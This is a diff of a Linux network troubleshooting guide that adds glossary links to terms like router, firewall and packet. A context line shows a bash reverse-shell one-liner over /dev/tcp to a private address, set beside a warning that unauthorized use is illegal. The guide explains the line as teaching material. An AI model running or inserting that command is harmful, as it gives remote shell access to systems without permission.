@@ -24,8 +24,8 @@ Network troubleshooting is a systematic process of isolating and identifying the
 Connectivity, performance, or security issues. This section covers the primary tools used for
 Network diagnostics on Linux systems and provides a methodology for approaching network problems.
 
-The key principle is **start simple and work from layer 1 upward.** Do not jump to Wireshark before
-Verifying that the cable is plugged in and the interface is up.
+The key principle is **start simple and work from layer 1 upward.** Do not jump to [Wireshark](/glossary/) before
+Verifying that the [cable](/glossary/) is plugged in and the interface is up.
 
 ## Diagnostic Methodology
 
@@ -144,7 +144,7 @@ ping -c 4 -s 1400 example.com
 
 ### TTL (Time to Live)
 
-The TTL field in the IP header is decremented by each router. When TTL reaches 0, the router sends
+The TTL field in the IP header is decremented by each [router](/glossary/). When TTL reaches 0, the router sends
 an ICMP Time Exceeded message back to the source. The initial TTL reveals the operating system:
 
 <div class="table-wrap">
@@ -169,7 +169,7 @@ ping -c 1 -t 1 8.8.8.8  # Will fail with "Time to live exceeded"
 
 ### When Ping Fails
 
-1. **Request timeout:** The host is down, a firewall is blocking ICMP, or the route is broken.
+1. **Request timeout:** The host is down, a [firewall](/glossary/) is blocking ICMP, or the route is broken.
 2. **Destination Host Unreachable:** The local router cannot reach the destination network.
 3. **Permission Denied:** Requires root for raw ICMP sockets, or the binary is not installed.
 
@@ -224,10 +224,10 @@ traceroute to example.com (93.184.216.34), 30 hops max, 60 byte packets
 ```
 
 - `* * *`: The probe timed out. This means the router is configured to not respond to ICMP Time
-  Exceeded, or ICMP is filtered. It does **not** necessarily mean the packet is being dropped.
-- High latency at a hop: The router may be slow to respond to ICMP Time Exceeded, but forwarding may
+  Exceeded, or ICMP is filtered. It does **not** necessarily mean the [packet](/glossary/) is being dropped.
+- High [latency](/glossary/) at a hop: The router may be slow to respond to ICMP Time Exceeded, but forwarding may
   still be fast. Look at the latency of subsequent hops -- if they are normal, the high-latency hop
-  is just slow to respond to traceroute probes.
+  is just slow to respond to [traceroute](/glossary/) probes.
 - Increasing latency: May indicate congestion, a slow link, or a longer physical path.
 
 ## tcpdump
@@ -260,7 +260,7 @@ tcpdump -i eth0 -tttt
 
 ### BPF Filter Expressions
 
-BPF expressions filter packets based on protocol fields. They are compiled to BPF bytecode and
+BPF expressions filter packets based on [protocol](/glossary/) fields. They are compiled to BPF bytecode and
 Executed in the kernel for efficiency.
 
 ```bash
@@ -511,7 +511,7 @@ bash -i >& /dev/tcp/192.168.1.100/4444 0>&1
 :::
 
 :::danger
-Using them without authorization is illegal.
+Using them without [authorization](/glossary/) is illegal.
 
 ## curl
 
@@ -921,7 +921,7 @@ nmap --script ssl-enum-ciphers -p 443 192.168.1.100
 
 ## iperf3
 
-`iperf3` measures network throughput (bandwidth) between two hosts. One host runs as a server, the
+`iperf3` measures network [throughput](/glossary/) ([bandwidth](/glossary/)) between two hosts. One host runs as a [server](/glossary/), the
 other as a client.
 
 ### Basic Usage
@@ -968,7 +968,7 @@ iperf3 -c 192.168.1.100 -J
 
 - **Bitrate &lt; expected:** Check for duplex mismatches, cable issues, NIC speed negotiation, or
   congestion on the path.
-- **Significant retransmissions:** Packet loss on the path. Check with `ping` and `mtr`.
+- **Significant retransmissions:** [Packet loss](/glossary/) on the path. Check with `ping` and `mtr`.
 - **High jitter (UDP):** Variable latency. Common on wireless links and congested networks.
 
 ## mtr (My Traceroute)
@@ -1092,4 +1092,4 @@ Network troubleshooting is like detective work - you follow clues from the physi
 
 - [Traffic Analysis](/07-network-tools/traffic-analysis/) - Deep packet inspection and protocol analysis techniques
 - [Layer 2 and Ethernet](/08-layer2/layer2-and-ethernet/) - How network tools operate at the data link layer
-- [TLS](/06-tls/tls/) - How encryption affects the visibility of network traffic to diagnostic tools
+- [TLS](/06-tls/tls/) - How [encryption](/glossary/) affects the visibility of network traffic to diagnostic tools
